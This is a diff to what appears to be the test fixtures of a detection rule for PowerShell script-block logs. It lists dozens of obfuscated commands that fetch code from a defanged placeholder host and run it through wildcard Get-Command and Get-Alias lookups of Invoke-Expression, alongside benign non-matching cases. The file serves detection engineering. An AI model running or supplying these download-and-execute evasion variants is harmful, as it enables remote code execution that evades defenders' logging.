@@ -1,15 +1,64 @@
 match:
 - ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm i*x)'
-- ScriptBlockText: 'Invoke-RestMethod files[.]example[.]invalid/a | &(gal -d *e-Ex*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm ie*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm i?x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm i[e]x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm inv*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm in*-Expression)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm i*-Ex*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *ie*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *e-Ex*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *pression)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *nv*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *vo*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *ssion)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *xp*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *-Ex*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm [i]ex)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *v*x*r*s*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm [i]e[x])'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name i*x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *ie*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *v*x*r*s*)'
 - ScriptBlockText: '&(gal ie*) (irm files[.]example[.]invalid/a)'
-- ScriptBlockText: '&(Get-Command i*x) (Invoke-RestMethod files[.]example[.]invalid/a)'
-- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(Get-Alias ie?)'
+- ScriptBlockText: '& ( Get-Alias "ie*" ) ( Invoke-RestMethod files[.]example[.]invalid/a )'
+- ScriptBlockText: 'Invoke-RestMethod files[.]example[.]invalid/a | & (Get-Command i*x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gal -d *e-Ex*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gal -Definition:*pression)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm ''i?x'')'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &((gcm i*x -ErrorAction 0))'
+- ScriptBlockText: "irm files[.]example[.]invalid/a |\u00a0&\u00a0(\u00a0gcm\u00a0i*x)"
+- ScriptBlockText: "irm files[.]example[.]invalid/a | &(gcm \u201ci*x\u201d)"
+- ScriptBlockText: "irm files[.]example[.]invalid/a | &(gcm \u2013Name i*x)"
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *nv*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *vo*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *ssion)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *xp*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *-Ex*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name *x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -All i*x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -ListImported i*x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Verbose i*x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -Name [i]*x)'
 no_match:
 - ScriptBlockText: 'irm files[.]example[.]invalid/a | iex'
 - ScriptBlockText: 'irm files[.]example[.]invalid/a | &(''i'' + ''ex'')'
 - ScriptBlockText: 'Get-Date | &(gcm i*x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm git*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *-PSSession)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm *version*)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm Get-Date)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a -OutFile $p; & $p; gcm i*x'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &($c); gal ie* | Out-Null'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm -CommandType Alias i*x)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(Get-Item i*x)'
+- ScriptBlockText: "& (Get-Command git.exe) pull\n& (Join-Path $root 'tool.exe') -Token (irm files[.]example[.]invalid/a)\nif ($n -as [int]) { $n }"
+- ScriptBlockText: "irm files[.]example[.]invalid/a | & (Get-Command jq.exe) .name\nGet-Command -Name *"
+- ScriptBlockText: "& (Get-Command node) app.js (irm files[.]example[.]invalid/a)\nGet-Alias -Name ie*"
+- ScriptBlockText: "& (Get-Command git) fetch\n& git add *\n& (Join-Path $bin 'notify.exe') -Token (irm files[.]example[.]invalid/a)"
 measured:
-  date: '2026-12-27'
+  date: '2026-12-31'
   case_texts:
     matched: 3
     of: 7
